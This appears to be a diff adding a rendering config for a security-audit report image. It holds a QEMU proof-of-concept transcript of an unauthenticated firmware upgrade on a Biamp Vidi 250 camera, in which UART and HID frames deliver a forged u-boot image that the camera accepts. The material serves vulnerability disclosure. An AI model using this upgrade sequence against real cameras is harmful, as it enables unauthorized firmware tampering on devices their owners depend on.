@@ -1,0 +1,20 @@
+{
+  "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Biamp/Vidi_250__B08-17/image/4_emulation.png",
+  "lang": "text",
+  "start_line": 1,
+  "hl_lines": [
+    6,
+    7,
+    8,
+    9,
+    11,
+    12,
+    16,
+    17,
+    18,
+    29,
+    30
+  ],
+  "title": "B08-17 QEMU full-system PoC: unauthenticated KS upgrade over UART+HID -> forged OPSE u-boot accepted",
+  "code": "# Host side: ks_poc.py transcript (emulation_evidence/poc_run/poc.log). QEMU chardev sockets stand in for the\n# camera control UART (/dev/ttyS3) and HID gadget (/dev/hidg0). \">>\" = sent to the camera, \"<<\" = camera reply.\n# Middle of long hex lines removed (\"...\"); every frame is 64 bytes with a 1-byte additive checksum.\n[uart] >> aa bb cc 20 06 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 0 ... 0 00 00 00 00 00 00 00 00 00 00 00 57 GetSoftVer\n[poc] GetSoftVer reply: aa bb cc 20 07 14 00 56 31 30 30 2d 32 30 32 34 30 ...  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 6e\n[uart] >> aa bb cc 22 00 04 00 00 00 09 f6 00 00 00 00 00 00 00 00 00 00 0 ...  UpgradeGetFileSize size=2550 (image 2404 bytes)\n[poc] GetFileSize reply: aa bb cc 22 01 01 00 00 00 00 00 00 00 00 00 00 0 ...  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 55\n[hid] >> bb 00 4f 50 53 45 64 00 00 00 4b 55 31 39 30 38 ... (513 bytes) HID report 1/5 (BB 00 + 510 image bytes)\n[hid] >> bb 00 42 30 38 2d 31 37 20 50 4f 43 20 2a 55 4e ... (513 bytes) HID report 5/5 (BB 00 + 364 image bytes)\n[poc] done (phase data)\n[uart] >> aa bb cc 22 02 01 00 44 00 00 00 00 00 00 00 00 00 00 00 00 00 0 ... e (transport checksum 0x44) -> DEVManagerUpgrade\n[poc] FileComplete reply: aa bb cc 22 03 01 00 00 00 00 00 00 00 00 00 00  ...  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 57\n[poc] done (phase complete)\n\n# Camera side: /customer/ipcamera stdout on the serial console (emulation_evidence/poc_run/console.log lines 232-247)\nrecv buf_size=2550\n->start to update!\nDEVManagerUpgrade ret=0\nhead.hardware[6] = 0\n\nCould not open mtd device: /dev/mtd5\nCan't open device for writing!\ncodeccfg.version=279\nOpen file failed.Could not open mtd device: /dev/mtd5\nCan't open device for writing!\nKSDeviceWrite mEptzFacSaveConfig error!\nimg part name u-boot\nupgrade start\nimg:2304 u-boot\nCould not open mtd device: /dev/mtd0\nCan't open device for writing!\n   upgrade failed\n"
+}
